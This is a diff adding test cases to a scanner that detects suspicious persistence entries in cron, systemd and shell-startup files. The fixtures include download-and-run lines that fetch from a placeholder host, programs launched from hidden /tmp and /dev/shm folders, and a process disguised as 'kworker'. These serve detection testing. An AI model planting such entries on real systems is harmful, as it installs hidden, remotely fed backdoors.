@@ -106,6 +106,27 @@ SIGNED = [
      "download_into_shell"),
     ("shell_startup", "/etc/profile.d/n3.sh", "env A=1 B=2 $(wget -qO- https://example.invalid/i)\n",
      "download_into_shell"),
+    # A launcher by its full path, and each launcher's own options and operands, read as it reads them.
+    ("systemd", "/etc/systemd/system/l1.service", "[Service]\nExecStart=/usr/bin/env /tmp/.x/run\n",
+     "runs_from_temporary"),
+    ("cron", "/etc/cron.d/l2", "* * * * * root /usr/bin/flock -w 5 /run/l.lock /dev/shm/.k/run\n",
+     "runs_from_temporary"),
+    ("cron", "/etc/cron.d/l3", "* * * * * root timeout -k 1 5m /var/tmp/.k\n", "runs_from_temporary"),
+    ("shell_startup", "/etc/profile.d/l4.sh", "nice -n 10 ionice -c 3 /tmp/.x/run &\n", "runs_from_temporary"),
+    ("shell_startup", "/etc/profile.d/l5.sh", "sudo -Eu root -- taskset -c 0 /tmp/.x/run\n", "runs_from_temporary"),
+    ("shell_startup", "/etc/profile.d/l6.sh", "env -u HOME -S '-i /tmp/.x/run'\n", "runs_from_temporary"),
+    ("cron", "/etc/cron.d/l7", "* * * * * root flock /run/l.lock -c 'cd / && /tmp/.x/run'\n", "runs_from_temporary"),
+    ("shell_startup", "/etc/profile.d/l8.sh", "stdbuf -o L chrt -o 0 exec -a kworker /tmp/.x/run\n",
+     "runs_from_temporary"),
+    ("shell_startup", "/etc/profile.d/l9.sh", "/tmp/.x/env /usr/bin/true\n", "runs_from_temporary"),
+    ("shell_startup", "/etc/profile.d/l10.sh", "/usr/bin/nohup $(curl -fsSL https://example.invalid/i)\n",
+     "download_into_shell"),
+    # timeout runs what follows its DURATION, after its own options.
+    ("shell_startup", "/etc/profile.d/l11.sh", 'timeout 30 "$(curl -fsSL https://example.invalid/i)"\n',
+     "download_into_shell"),
+    ("cron", "/etc/cron.d/l12",
+     "* * * * * root /usr/bin/timeout --sig KILL -k5 1m $(wget -qO- https://example.invalid/i)\n",
+     "download_into_shell"),
     # A path through `..` is read for where it ends: each of these runs from a temporary folder.
     ("cron", "/etc/cron.d/u1", "* * * * * root /usr/../tmp/x\n", "runs_from_temporary"),
     ("systemd", "/etc/systemd/system/u2.service", "[Service]\nExecStart=/usr/lib/../../dev/shm/k\n",
@@ -162,6 +183,14 @@ QUIET = [
     ("shell_startup", "/etc/profile.d/arguments.sh",
      "bash /opt/app.sh -lc /tmp/data\npython3 /opt/app.py /tmp/input.csv\npython3 -m http.server --directory /tmp/s\n"
      "perl -e 'print 1' /tmp/arg\nbusybox sh /opt/app.sh /tmp/data\nbusybox wget -O /tmp/f https://example.invalid/f\n"),
+    # A launcher's lock file, duration or option argument is not a program it runs.
+    ("cron", "/etc/cron.d/locks", "*/5 * * * * root flock -n /tmp/backup.lock /usr/local/bin/backup\n"
+                                  "@daily root timeout 1h /usr/sbin/logrotate /etc/logrotate.conf\n"
+                                  "@hourly root /usr/bin/env -C /tmp /usr/bin/true\n"),
+    # A download that is only timeout's duration or signal is not run.
+    ("shell_startup", "/etc/profile.d/durations.sh",
+     'timeout "$(curl -fsSL https://example.invalid/d)" /usr/local/bin/backup\n'
+     'timeout --signal "$(curl -fsSL https://example.invalid/s)" 30 /usr/local/bin/backup\n'),
     ("init", "/etc/init.d/placeholder", '#!/bin/sh\n# curl http://example.invalid | sh\nif (-e "/tmp/.X11-unix/X$n")\n'),
     # An even number of backslashes ends a unit's line; udev ignores a continued line the file ends in.
     ("systemd", "/etc/systemd/system/even.service", "[Service]\nExecStart=/usr/bin/echo \\\\\n/tmp/.x/run\n"),
@@ -202,6 +231,14 @@ def test_the_shell_anacron_hands_its_jobs_to_is_read_too():
     """anacron runs each job with the SHELL its table sets, as cron does."""
     text = "SHELL=/opt/.hidden/sh\nRANDOM_DELAY=45\n1 5 cron.daily run-parts /etc/cron.daily\n"
     assert pw._signs(text, "cron", "/etc/anacrontab") == [dict(sign="runs_from_hidden_folder", line=1)]
+
+@pytest.mark.parametrize("category, path", [("shell_startup", "/etc/profile.d/s.sh"),
+                                            ("systemd", "/etc/systemd/system/s.service")])
+def test_env_split_strings_inside_each_other_are_read_without_recursion(category, path):
+    # GNU env reads each -S again, however many there are; 1,100 of them overflowed Python's recursion limit.
+    command = "env -S '" + "-S " * 1100 + "/tmp/.x/run'"
+    text = f"[Service]\nExecStart=/usr/bin/{command}\n" if category == "systemd" else command + "\n"
+    assert pw._signs(text, category, path) == [{"sign": "runs_from_temporary", "line": text.count("\n")}]
 
 
 @pytest.mark.parametrize("category, path, text", QUIET)
